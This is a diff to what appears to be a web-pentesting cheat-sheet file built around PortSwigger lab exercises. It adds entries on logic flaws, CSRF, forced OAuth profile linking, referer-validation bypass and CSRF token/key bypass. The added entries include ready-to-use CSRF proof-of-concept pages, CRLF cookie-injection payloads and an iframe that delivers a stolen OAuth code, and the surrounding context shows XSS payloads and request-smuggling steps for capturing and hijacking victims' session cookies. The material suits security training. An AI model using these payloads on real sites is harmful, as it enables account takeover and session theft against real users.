@@ -137,7 +137,7 @@ Additionally, check manually:
   - **Script src** -> \`"></script><img src=x onerror=alert(1)>\`
   - **JS/JSON object** -> \`"}</script><img src=x onerror=alert(1)>\`
   - **HTML attribute** -> \`'/><img src=x onerror=alert(1)>\`
-- [ ] If \`Vary: User-Agent\` -> leak the victim's UA first (post \`<img src=COLLABORATOR>\` in comments), then replay with that UA
+- [ ] If \`Vary: User-Agent\` -> leak the victims UA first (post \`<img src=COLLABORATOR>\` in comments), then replay with that UA
 - [ ] If unkeyed param like \`utm_content\` exists -> try **parameter cloaking** with \`;\` to override keyed params (e.g. \`&utm_content=x;callback=alert(1)\`)
 
 ## 6. Poisoning the Cache
@@ -511,9 +511,9 @@ x=
 ##### START REQUEST SMUGGLING: Capture user request (CL.TE)
 - [ ] Find a storage endpoint (e.g. comment form) that displays your submitted data back to you
 - [ ] Smuggle a request (POST/GET) to that endpoint using **your own** session cookie + CSRF token
-- [ ] Put the capture param (e.g. \`comment=\`) as the **last** body param - the victim's request gets appended here
+- [ ] Put the capture param (e.g. \`comment=\`) as the **last** body param - the victims request gets appended here
 - [ ] \`Content-Length\` of the **wrapper request** (the visible GET/POST): make sure it is autoset by Burp
-- [ ] \`Content-Length\` of the **smuggled request** (the hidden POST): set it **larger** to the size of the smuggled request body + a GET to the /. Increase or decrease from there - the difference is how many bytes of the victim's request get captured
+- [ ] \`Content-Length\` of the **smuggled request** (the hidden POST): set it **larger** to the size of the smuggled request body + a GET to the /. Increase or decrease from there - the difference is how many bytes of the victims request get captured
 - [ ] Send the request, wait for a victim to browse, then check the endpoint for captured data
 
 **Example request** (CL.TE)
@@ -537,10 +537,10 @@ Content-Length: 950
 csrf=uGfrPZyvcpaKbsKZRaTCWi9z90RWB5oH&postId=7&name=testbro&email=testbro%40test.nl&website=http%3A%2F%2Fwww.test.nl&comment=
 \`\`\`
 - [ ] Trigger capture: wait for a victim request, or make one yourself - it appends after \`comment=\` and gets stored
-- [ ] Check the endpoint for a stored comment containing the victim's headers and session cookie
+- [ ] Check the endpoint for a stored comment containing the victims headers and session cookie
     - [ ] If truncated, increase the smuggled \`Content-Length\` gradually (e.g. 950 > 960) and resend
     - [ ] If it times out, the request wasn't large enough to fill the smuggled \`Content-Length\` - **reduce** it and try again
-- [ ] Extract the victim's session cookie and hijack their session
+- [ ] Extract the victims session cookie and hijack their session
 ##### END REQUEST SMUGGLING: Capture user request (CL.TE)`
             },
             {
@@ -623,7 +623,7 @@ Content-Type: application/x-www-form-urlencoded
 X-Ignore: x
 \`\`\`
 **3 capture user request payload (comparable to CL.TE 'capture user request')**
-The smuggled POST stores the victim's next request on the back-end. The attacker retrieves it, extracts the session cookie, and hijacks the session. Tune Content-Length to control how much of the victim's request gets captured.
+The smuggled POST stores the victims next request on the back-end. The attacker retrieves it, extracts the session cookie, and hijacks the session. Tune Content-Length to control how much of the victims request gets captured.
 
 > Full request:
 \`\`\`http
@@ -712,7 +712,7 @@ GET /pathThatDoesNotExist40412345 HTTP/1.1\\r\\n
 X-Ignore: x
 \`\`\`
 **2 payload to intruder, wait for response**
-Repeatedly send the smuggle request to desynchronize the response queue. When a legitimate user authenticates, their response (including the \`Set-Cookie\` header) ends up queued for the attacker's connection.
+Repeatedly send the smuggle request to desynchronize the response queue. When a legitimate user authenticates, their response (including the \`Set-Cookie\` header) ends up queued for the attackers connection.
 
 Send the request below to Burp Intruder with these settings:
 - Attack type: **Sniper**
@@ -737,7 +737,7 @@ X-Ignore: x\\r\\n
 \\r\\n
 \`\`\`
 **3 capture user response payload**
-After several iterations, one of the Intruder responses will contain a victim's session cookie (look for responses that differ in size or contain an unexpected \`Set-Cookie\` header). Use that cookie to access the admin panel.
+After several iterations, one of the Intruder responses will contain a victims session cookie (look for responses that differ in size or contain an unexpected \`Set-Cookie\` header). Use that cookie to access the admin panel.
 ...
 ##### END EXPLOITATION
 `
@@ -765,7 +765,7 @@ After several iterations, one of the Intruder responses will contain a victim's 
         ]
     },
     {
-        chapter: "3. Authentication & Session Attacks",
+        chapter: "3. Authentication, logic flaws & Session Attacks",
         chapter_commands: [
             {
                 title: "Brute-forcing a 'stay-logged-in' cookie",
@@ -794,15 +794,14 @@ Log in with 'stay logged in' checked. This adds a \`stay-logged-in\` cookie - a 
 - Payload type: Simple list (e.g. fasttrack.txt)
 - Payload processing (in order):
     - 1) Hash: MD5           \t -> lowercase hex
-    - 2) Add prefix: 'carlos:' \t -> 'carlos:hashed_password'
+    - 2) Add prefix: 'carlos:' \t -> 'carlos:hashed-password'
     - 3) Encode: Base64
-
+    
 # 5. send the request, monitor the responses for a different Content-Length or a successful response
-
 ##### END EXPLOITATION`
             },
             {
-                title: "'username enumeration' attack",
+                title: "Username enumeration attack",
                 explanation: "Use 'username enumeration' to determine valid usernames",
                 language: "language-markdown",
                 command: "Username enumeration",
@@ -862,6 +861,270 @@ multiple techniques on how to detect a username enumeration vulnerability based 
 
 ### --- DIFFERENT response technique END --- ###
 
+##### END EXPLOITATION`
+            },
+            {
+                title: "exploit 'logical flaws' within webapps",
+                explanation: "Use 'logic flaws' to ",
+                language: "language-markdown",
+                command: "logical flaws exploitation",
+                command_variation: `##### REQUIREMENTS:
+- There is a logical flaw present in input validation
+
+##### REFERENCE:
+- https://portswigger.net/web-security/logic-flaws/examples/lab-logic-flaws-inconsistent-handling-of-exceptional-input
+- https://portswigger.net/web-security/logic-flaws/examples/lab-logic-flaws-infinite-money
+
+##### DESCRIPTION:
+Exploit logical flaws in a web application
+
+##### START EXPLOITATION
+
+### --- EXAMPLE: exceptional input handling (characters get truncated) --- ###
+1. Register a new account using an overly long e-mail address (255+ characters before the @, e.g. \`test....@dontwannacry.com\`).
+2. Verify the account and log in. On the "My Account" page, observe that the displayed e-mail address is truncated to 255 characters.
+3. Repeat the registration process, this time using an e-mail address of your choosing.
+
+### --- EXAMPLE: infinite money --- ###
+1. Log in to the account \`wiener:peter\` and note that your current store credit is $100.
+2. Purchase a gift card for $10.
+3. At the bottom of the page, register your e-mail address for the newsletter to retrieve a 30% discount code.
+4. Apply the discount code to the gift card and observe that the price drops to $7.
+5. Purchase the gift card and redeem it. Your store credit is now $103.
+
+# Tip: utilize Burpsuite Macro's to automate this: 
+# https://youtu.be/3pqYcbnAHtY?si=QUBEA32OrBX6HLlh (2.44)
+1. On the top navbar, click on \`>_\` (Search).
+2. Type "macro", press ENTER, and click "Add" under "Macros".
+3. Add the macro by selecting the required requests (use Cmd + click to select multiple).
+4. Once the macro is created, add a session handling rule so the macro is invoked when a request matches a given scope (e.g. \`test.domain\`).
+5. Go to Intruder and send null payloads — the macro will trigger on each request, refreshing session state before the payload is sent.
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "'CSRF: detection & requirements'",
+                explanation: "Use 'CSRF' to detect if an endpoint is vulnerable and understand the requirements for a successful attack",
+                language: "language-markdown",
+                command: "CSRF: detection & requirements",
+                command_variation: `##### REQUIREMENTS:
+- A relevant action.
+- Cookie-based session handling.
+- No unpredictable request parameters.
+
+##### REFERENCE:
+https://portswigger.net/web-security/csrf#what-is-csrf
+
+##### EXAMPLE start
+> 1. Example Request
+Suppose an application contains a function that lets the user change the email address on their account. When a user performs this action, they make an HTTP request like the following
+\`\`\`
+POST /email/change HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+Cookie: session=yvthwsztyeQkAPzeQ5gHgTvlyxHfsAfE
+
+email=wiener@normal-user.com
+\`\`\`
+> 2. Possible CSRF payload (generate with Burp: (right click on request > engagement tools > generate CSRF POC)
+
+\`\`\`
+<html>
+    <body>
+        <form action="https://vulnerable-website.com/email/change" method="POST">
+            <input type="hidden" name="email" value="pwned@evil-user.net" />
+        </form>
+        <script>
+            document.forms[0].submit();
+        </script>
+    </body>
+</html>
+\`\`\`
+- Subject: 
+    - INVALID REFERER HEADER \t--> CSRF: Broken referer validation
+    - CSRF token and/or key present \t--> CSRF: Token and/or key
+##### EXAMPLE end`
+            },
+            {
+                title: "'CSRF: Forced OAuth Profile Linking' attack",
+                explanation: "Abuse a missing state parameter on the OAuth linking callback to CSRF the attackers social profile onto a victim account, then login-as-victim via social login.",
+                language: "language-markdown",
+                command: "CSRF: OAuth Profile Linking",
+                command_variation: `##### REQUIREMENTS:
+- Target app supports OAuth2 profile linking alongside classic login
+- The OAuth callback endpoint (e.g. /oauth-linking) lacks a 'state' parameter
+- Victim has an active session on the target
+
+##### REFERENCE:
+https://portswigger.net/web-security/oauth/lab-oauth-forced-oauth-profile-linking
+
+##### DESCRIPTION:
+The profile-linking callback accepts a fresh authorization code without CSRF protection. The 'code' is bound to the ATTACKERs identity at the Identity Provider, but the linking action is performed against whichever session hits the callback. By forcing the victims authenticated browser to load the callback URL, the attackers social profile gets linked to the victims account. The attacker can then log in as the victim via "Log in with social media".
+
+##### START EXPLOITATION
+
+1. Detect OAuth2
+curl https://{{RHOST}}/.well-known/openid-configuration
+curl https://{{RHOST}}/.well-known/oauth-authorization-server
+
+Or watch proxy history for: \`/auth?client_id=...&redirect_uri=...&response_type=code&scope=...\`
+
+2. Map the normal linking flow with your own accounts
+- Log in with classic creds (wiener:peter)
+- Click "Attach a social profile" and complete OAuth with social creds (peter.wiener:hotdog)
+- Log out, then "Log in with social media" to confirm linking works
+- In proxy history confirm \`/auth?client_id=...\` has NO 'state' parameter (that is the vuln)
+
+3. Capture a fresh, unused authorization code
+- Burp intercept ON
+- Click "Attach a social profile" again
+- Forward requests until GET /oauth-linking?code=... is intercepted
+- Right-click -> Copy URL
+- DROP the request (forwarding consumes the code; dropping keeps it valid)
+- Intercept OFF
+
+4. Prepare attacker state
+- Log out of the target (otherwise your own browser completes the flow instead of the victims)
+
+5. Host the CSRF payload on the exploit server (Store + Deliver to victim)
+<iframe src="https://{{RHOST}}/oauth-linking?code=STOLEN-CODE"></iframe>
+
+6. Victim executes
+Admin's authenticated browser loads the iframe and hits /oauth-linking?code=... No state check => attackers social profile is linked to admin's account
+
+7. Log in as admin
+- Back to target -> "Log in with social media"
+- You are now admin -> admin panel -> delete carlos
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "'CSRF: Broken referer validation'",
+                explanation: "Abuse a weak referer validation to perform a CSRF attack",
+                language: "language-markdown",
+                command: "CSRF: Broken referer validation",
+                command_variation: `##### REQUIREMENTS:
+- error message: "Invalid referer header"
+
+##### REFERENCE:
+https://portswigger.net/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-broken
+https://portswigger.net/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-depends-on-header-being-present
+
+##### DESCRIPTION:
+abuse a CSRF validation with weak referer validation 
+
+> history.pushState()
+The history.pushState() method allows you to modify the browser's history and URL without triggering a page reload. By using it to set the URL to include the target domain, you can bypass referer checks that only validate the domain portion of the referer header.
+
+##### START EXPLOITATION
+1. find the vulnerable CSRF endpoint, generate a payload with Burp (right click on request > engagement tools > generate CSRF POC)
+
+\`\`\`
+<html>
+  <meta name="referrer" content="never">
+  <body>
+    <script>
+        history.pushState('', '', '/?{{RHOST}}');
+    </script>
+    <form action="https://{{RHOST}}/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="test1234&#64;test&#46;nl" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      document.forms[0].submit();
+    </script>
+  </body>
+</html>
+\`\`\`
+2. submit the payload, observe the "Invalid referer header" error message
+3. modify the \`history.pushState('', '', '/');\` to include the target domain, e.g.:
+history.pushState('', '', '/?{{RHOST}}');
+
+4. resend the payload, observe that it is now working.
+5. OPTIONAL: when making use of the exploit-server, add an extra header
+\`Referrer-Policy: unsafe-url\`
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "CSRF: Token and/or key bypass",
+                explanation: "Bypass CSRF tokens and/or keys restrictions to perform a CSRF attack",
+                language: "language-markdown",
+                command: "CSRF: Token and/or key bypass",
+                command_variation: `##### REQUIREMENTS:
+- error message: "Invalid referer header"
+
+##### REFERENCE:
+https://portswigger.net/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-broken
+https://portswigger.net/web-security/csrf/bypassing-referer-based-defenses/lab-referer-validation-depends-on-header-being-present
+
+##### DESCRIPTION:
+abuse a CSRF validation with weak referer validation 
+
+> history.pushState()
+The history.pushState() method allows you to modify the browser's history and URL without triggering a page reload. By using it to set the URL to include the target domain, you can bypass referer checks that only validate the domain portion of the referer header.
+
+##### START EXPLOITATION
+1. Testing CSRF tokens (with only CSRF TOKEN present)
+- remove the CSRF token and see is the application accepts the request
+- change the request method from POST to GET
+- validate if the CSRF token is tied to the user session
+  
+2. Testing CSRF tokens and CSRF cookies (with CSRF token and CSRF key present)
+- Check if the CSRF token is tied to the CSRF cookie
+  + Submit an invalid CSRF token
+  + Submit an valid CSRF token from another user
+  + Submit a valid CSRF token and cookie from another user
+
+---
+account name \t: wiener
+csrf token \t\t: cXLDZ6jsLF9Y22Cn1Add1B8enDIMtV6y
+csrf key \t\t: xtXvo1gOFBghvvPFAH7vxGU4bxkLIcuU
+
+##### CSRF token + key present, but not tied to the user session
+1. If user 1 his "CSRF TOKEN" and "CSRF KEY" are accepted for user 2, the next step is to look for header injection - for example, a search function (or any user input) that sets a cookie.
+/?search=test;%0d%0aSet-Cookie:%20csrfkey=sup
+
+2. generate A PoC to change, for example, the users email (excute on user 2, csrf token & key from user 1)
+\`\`\`html
+<html>
+  <body>
+    <form action="https://0aba00a004fd33c6805e491c00d30030.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="test1234&#64;test&#46;nl" />
+      <input type="hidden" name="csrf" value="plvtF4qi6yDTi3rumDYi8EoptP5alz7q" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      history.pushState('', '', '/');
+    </script>
+      <img src="https://0aba00a004fd33c6805e491c00d30030.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrfKey=CvX3j2Xgyelz1Ez5ixwMFKMzcL7mMjBC%3b%20SameSite=None" onerror="document.forms[0].submit();">
+  </body>
+</html>
+\`\`\`
+##### CSRF token + key present, but not tied to the user session
+---
+##### CSRF token duplicated in cookie
+1. find a spot where you can inject a header, e.g. set a cookie
+https://0af600e9048be5f98194987400c60042.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=X7wLs7gu1QGhZ0fV8QXkygfYvTzsXucg%3b%20SameSite=None
+
+2. generate A PoC to change the users email
+\`\`\`
+<html>
+  <body>
+    <form action="https://0af600e9048be5f98194987400c60042.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="test1234515&#64;test&#46;nl" />
+      <input type="hidden" name="csrf" value="X7wLs7gu1QGhZ0fV8QXkygfYvTzsXucg" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <script>
+      history.pushState('', '', '/');
+    </script>
+      <img src="https://0af600e9048be5f98194987400c60042.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=X7wLs7gu1QGhZ0fV8QXkygfYvTzsXucg%3b%20SameSite=None" onerror="document.forms[0].submit();">
+  </body>
+</html>
+\`\`\`
+##### CSRF token duplicated in cookie
 ##### END EXPLOITATION`
             },
         ]
